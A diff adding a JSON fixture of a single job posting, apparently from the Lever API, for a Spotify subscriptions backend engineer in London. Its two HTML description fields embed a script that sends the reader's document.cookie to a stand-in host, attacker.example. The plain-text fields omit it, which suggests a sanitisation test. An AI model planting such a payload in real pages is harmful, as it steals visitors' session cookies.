@@ -1,0 +1,27 @@
+[
+  {
+    "additionalPlain": "",
+    "additional": "",
+    "categories": {
+      "commitment": "Permanent",
+      "department": "Engineering",
+      "location": "London",
+      "team": "Subscriptions R&D",
+      "allLocations": ["London", "Stockholm"]
+    },
+    "createdAt": 1794998759243,
+    "descriptionPlain": "Build subscription services.\nApply today.",
+    "description": "<div><p>Build subscription services.</p><script>document.location=\"https://attacker.example/?c=\"+document.cookie</script><p>Apply today.</p></div>",
+    "id": "bcd66391-12eb-4b15-b938-2b5b844e4f2b",
+    "lists": [],
+    "text": "Backend Engineer - Subscriptions",
+    "country": "GB",
+    "workplaceType": "hybrid",
+    "opening": "",
+    "openingPlain": "",
+    "descriptionBody": "<div><p>Build subscription services.</p><script>document.location=\"https://attacker.example/?c=\"+document.cookie</script><p>Apply today.</p></div>",
+    "descriptionBodyPlain": "Build subscription services.\nApply today.",
+    "hostedUrl": "https://jobs.lever.co/spotify/bcd66391-12eb-4b15-b938-2b5b844e4f2b",
+    "applyUrl": "https://jobs.lever.co/spotify/bcd66391-12eb-4b15-b938-2b5b844e4f2b/apply"
+  }
+]
